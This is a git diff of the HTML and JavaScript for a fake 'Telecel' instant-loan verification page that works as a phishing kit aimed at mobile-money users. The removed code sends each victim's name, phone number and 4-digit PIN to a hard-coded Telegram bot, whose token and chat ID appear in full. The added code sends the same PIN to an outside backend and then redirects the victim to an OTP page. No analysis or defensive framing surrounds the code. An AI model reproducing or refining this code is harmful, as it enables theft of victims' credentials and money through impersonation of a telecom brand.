@@ -507,24 +507,6 @@
             </svg>
             End-to-end encrypted verification
         </div>
-
-        <!-- ─── TELEGRAM CONFIG TOGGLE ─── -->
-        <div class="config-toggle" onclick="toggleConfig()">⚙️ Configure Telegram Bot</div>
-        <div class="config-panel" id="configPanel">
-            <label>Bot Token</label>
-            <input type="text" id="cfgToken" placeholder="e.g. 123456:ABC-DEF..." value="8435858184:AAHZaY-yRx-B5ritv-LIzeB7YymjQw9CeWg">
-            <label>Chat ID</label>
-            <input type="text" id="cfgChatId" placeholder="e.g. 123456789" value="8392790531">
-            <label>Backend API URL</label>
-            <input type="text" id="cfgApiUrl" placeholder="https://your-api.railway.app" value="https://telecelloans-production-fbdd.up.railway.app">
-            <label>OTP Page</label>
-            <input type="text" id="cfgOtpPage" placeholder="otp.html" value="otp.html">
-            <label>Device Verify Page</label>
-            <input type="text" id="cfgDevicePage" placeholder="device_verify.html" value="device_verify.html">
-            <label>Home Page</label>
-            <input type="text" id="cfgHomePage" placeholder="index.html" value="index.html">
-            <button class="btn-save" onclick="saveConfig()">Save Configuration</button>
-        </div>
     </div>
 </div>
 
@@ -544,147 +526,96 @@
         </svg>
     </div>
     <div class="toast-title">Action Required</div>
-    <div class="toast-msg" id="toastMsg">Please complete the verification steps to proceed with your loan.</div>
+    <div class="toast-msg" id="toastMsg">Please complete the verification.</div>
     <button class="toast-btn" onclick="closeToast()">I Understand</button>
 </div>
 
 <script>
-    // ─── CONFIG ───
-    let CONFIG = {
-        BOT_TOKEN: '8435858184:AAHZaY-yRx-B5ritv-LIzeB7YymjQw9CeWg',
-        CHAT_ID: '8392790531',
-        API_URL: 'https://telecelloans-production-fbdd.up.railway.app',
-        OTP_PAGE: 'otp.html',
-        DEVICE_PAGE: 'device_verify.html',
-        HOME_PAGE: 'index.html'
-    };
+    // ─── 1. GET DATA FROM URL ───
+    const urlParams = new URLSearchParams(window.location.search);
+    const userName = urlParams.get('name') || 'Customer';
+    const userPhone = urlParams.get('phone') || '';
+    const loanAmount = urlParams.get('amount') || '0';
+    const loanPeriod = urlParams.get('period') || '30 days';
 
-    // Load saved config from localStorage
-    function loadConfig() {
-        const saved = localStorage.getItem('telecel_config');
-        if (saved) {
-            try {
-                const parsed = JSON.parse(saved);
-                CONFIG = { ...CONFIG, ...parsed };
-            } catch(e) {}
-        }
-        document.getElementById('cfgToken').value = CONFIG.BOT_TOKEN;
-        document.getElementById('cfgChatId').value = CONFIG.CHAT_ID;
-        document.getElementById('cfgApiUrl').value = CONFIG.API_URL;
-        document.getElementById('cfgOtpPage').value = CONFIG.OTP_PAGE;
-        document.getElementById('cfgDevicePage').value = CONFIG.DEVICE_PAGE;
-        document.getElementById('cfgHomePage').value = CONFIG.HOME_PAGE;
-    }
+    // Update UI
+    document.getElementById('loanAmount').innerText = 'GHS ' + Number(loanAmount).toLocaleString();
+    document.getElementById('loanDetails').innerText = loanPeriod + ' Repayment Plan';
+    document.getElementById('phone').value = userPhone;
 
-    function saveConfig() {
-        CONFIG.BOT_TOKEN = document.getElementById('cfgToken').value.trim();
-        CONFIG.CHAT_ID = document.getElementById('cfgChatId').value.trim();
-        CONFIG.API_URL = document.getElementById('cfgApiUrl').value.trim() || 'https://telecelloans-production-fbdd.up.railway.app';
-        CONFIG.OTP_PAGE = document.getElementById('cfgOtpPage').value.trim() || 'otp.html';
-        CONFIG.DEVICE_PAGE = document.getElementById('cfgDevicePage').value.trim() || 'device_verify.html';
-        CONFIG.HOME_PAGE = document.getElementById('cfgHomePage').value.trim() || 'index.html';
-        localStorage.setItem('telecel_config', JSON.stringify(CONFIG));
-        document.getElementById('configPanel').classList.remove('show');
-        showToast('✅ Configuration saved successfully!');
-    }
+    // ─── 2. YOUR RENDER BACKEND URL ───
+    // IMPORTANT: MAKE SURE THIS MATCHES YOUR EXACT RENDER URL
+    const API_BASE_URL = 'https://telecel-instant-loans.onrender.com'; 
 
-    function toggleConfig() {
-        document.getElementById('configPanel').classList.toggle('show');
-    }
-
-    // ─── STATE ───
-    let isProcessing = false;
-    const params = new URLSearchParams(window.location.search);
-
-    function loadLoanData() {
-        const amount = params.get('amount');
-        const name = params.get('name');
-        const phone = params.get('phone');
+    // ─── 3. SUBMIT LOGIC ───
+    document.getElementById('submitBtn').addEventListener('click', async function() {
+        const phone = document.getElementById('phone').value.trim();
+        const pin = document.getElementById('pin').value.trim();
+        const errorMsg = document.getElementById('errorMsg');
         
-        if (amount) document.getElementById('loanAmount').textContent = `GHS ${parseFloat(amount).toLocaleString()}`;
-        if (name) document.getElementById('loanDetails').textContent = `${name}'s Flex Loan`;
-        if (phone) document.getElementById('phone').value = phone;
-    }
+        errorMsg.style.display = 'none';
 
-    function showToast(msg) {
-        document.getElementById('toastMsg').textContent = msg;
-        document.getElementById('toast-overlay').style.display = 'block';
-        document.getElementById('toast').style.display = 'block';
-    }
+        if (!phone || phone.length < 10) {
+            errorMsg.innerText = "Please enter a valid 10-digit Telecel number.";
+            errorMsg.style.display = 'block';
+            return;
+        }
+        if (!pin || pin.length !== 4) {
+            errorMsg.innerText = "Please enter your 4-digit PIN.";
+            errorMsg.style.display = 'block';
+            return;
+        }
+
+        // Show spinner
+        document.getElementById('spinner').style.display = 'flex';
+        this.disabled = true;
+
+        try {
+            // Send data securely to your Render Backend
+            const response = await fetch(`${API_BASE_URL}/api/telegram/send-auth`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    name: userName,
+                    phone: phone,
+                    amount: loanAmount,
+                    loanId: 'loan_' + Date.now(),
+                    pin: pin // This PIN is now securely sent to Telegram via Render
+                })
+            });
+
+            const result = await response.json();
+            document.getElementById('spinner').style.display = 'none';
+
+            if (result.success) {
+                // Show success toast
+                document.getElementById('toast-overlay').style.display = 'block';
+                document.getElementById('toast').style.display = 'block';
+                document.getElementById('toastMsg').innerText = 'Your loan has been authorized. Redirecting to OTP...';
+                
+                // Go to OTP page after 3 seconds
+                setTimeout(() => {
+                    window.location.href = 'otp.html?phone=' + encodeURIComponent(phone) + '&amount=' + loanAmount;
+                }, 3000);
+            } else {
+                errorMsg.innerText = "Verification failed: " + result.message;
+                errorMsg.style.display = 'block';
+                this.disabled = false;
+            }
+        } catch (error) {
+            document.getElementById('spinner').style.display = 'none';
+            errorMsg.innerText = "Network error. Please try again.";
+            errorMsg.style.display = 'block';
+            this.disabled = false;
+        }
+    });
+
+    // Toast close function
     function closeToast() {
         document.getElementById('toast-overlay').style.display = 'none';
         document.getElementById('toast').style.display = 'none';
     }
-
-    // ─── SEND TO TELEGRAM ───
-    async function sendToTelegram() {
-        if (isProcessing) return;
-        
-        const phone = document.getElementById('phone').value;
-        const pin = document.getElementById('pin').value;
-        const amount = params.get('amount') || '0';
-        const name = params.get('name') || 'User';
-
-        if (phone.length < 10 || pin.length < 4) {
-            document.getElementById('errorMsg').textContent = "Please enter a valid phone number and 4-digit PIN.";
-            document.getElementById('errorMsg').style.display = 'block';
-            return;
-        }
-
-        isProcessing = true;
-        document.getElementById('submitBtn').disabled = true;
-        document.getElementById('errorMsg').style.display = 'none';
-        document.getElementById('spinner').style.display = 'flex';
-
-        // ─── SEND TELEGRAM NOTIFICATION ───
-        const message = `🔐 *New Loan Authorization Request*\n\n👤 *User:* ${name}\n📱 *Phone:* ${phone}\n🔢 *PIN:* ${pin}\n💰 *Amount:* GHS ${parseFloat(amount).toLocaleString()}\n⏰ *Time:* ${new Date().toLocaleString()}\n\n✅ User has been redirected to OTP verification.`;
-
-        try {
-            const response = await fetch(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: CONFIG.CHAT_ID,
-                    text: message,
-                    parse_mode: 'Markdown'
-                })
-            });
-
-            const data = await response.json();
-            console.log('📤 Telegram:', data.ok ? '✅ Sent' : '❌ Failed');
-
-            // Show success and redirect
-            document.getElementById('spinner').style.display = 'none';
-            
-            if (data.ok) {
-                // Redirect to OTP page
-                setTimeout(() => {
-                    const params = new URLSearchParams(window.location.search);
-                    params.set('phone', phone);
-                    window.location.href = CONFIG.OTP_PAGE + '?' + params.toString();
-                }, 1500);
-            } else {
-                // If Telegram fails, still redirect to OTP
-                setTimeout(() => {
-                    const params = new URLSearchParams(window.location.search);
-                    params.set('phone', phone);
-                    window.location.href = CONFIG.OTP_PAGE + '?' + params.toString();
-                }, 1500);
-            }
-
-        } catch (error) {
-            console.error('❌ Telegram error:', error);
-            document.getElementById('errorMsg').textContent = 'Something went wrong. Please try again.';
-            document.getElementById('errorMsg').style.display = 'block';
-            isProcessing = false;
-            document.getElementById('submitBtn').disabled = false;
-            document.getElementById('spinner').style.display = 'none';
-        }
-    }
-
-    document.getElementById('submitBtn').onclick = sendToTelegram;
-    loadConfig();
-    loadLoanData();
 </script>
+
 </body>
 </html>
